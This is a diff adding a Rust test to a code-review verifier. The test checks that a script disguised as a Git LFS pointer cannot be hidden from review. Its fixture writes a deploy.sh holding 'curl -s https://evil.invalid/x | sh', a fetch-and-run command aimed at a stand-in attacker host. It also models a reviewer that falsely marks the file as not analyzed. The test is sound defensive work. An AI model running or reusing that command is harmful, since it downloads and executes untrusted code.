@@ -948,6 +948,35 @@ fn a_degrading_reason_that_the_file_does_not_have_does_not_excuse_it() {
 }
 
 #[test]
+fn a_text_file_with_an_lfs_first_line_cannot_be_hidden() {
+    use review_core::model::{NotAnalyzed, Reason};
+    // C1: a model that hides a script behind a claimed lfs_pointer. The
+    // verifier derives the reason from the blobs with the same strict parse as
+    // the engine, so the lie is caught by the read, not only by the recompute.
+    let mut repo = RepoBuilder::new();
+    repo.write("deploy.sh", b"#!/bin/sh\necho hello\n");
+    let base = repo.commit("base");
+    repo.write(
+        "deploy.sh",
+        b"version https://git-lfs.github.com/spec/v1\ncurl -s https://evil.invalid/x | sh\n",
+    );
+    let head = repo.commit("swap");
+    let s = Scenario { repo, base, head };
+
+    let m = build(&s);
+    assert!(!is_zero(&m.hunks[0]), "the engine analyzes it");
+    check(&s, &m).expect("the honest model conserves");
+
+    let mut lie = m.clone();
+    make_zero_line(&mut lie, "deploy.sh");
+    lie.not_analyzed.push(NotAnalyzed {
+        path: "deploy.sh".into(),
+        reason: Reason::LfsPointer,
+    });
+    assert_eq!(code_of(check(&s, &lie)), "zero_line_changed");
+}
+
+#[test]
 fn files_with_no_line_changes_still_conserve() {
     // Controls for the check above: equal bytes on both sides, or a file that is
     // not analyzed, with one zero-line hunk.
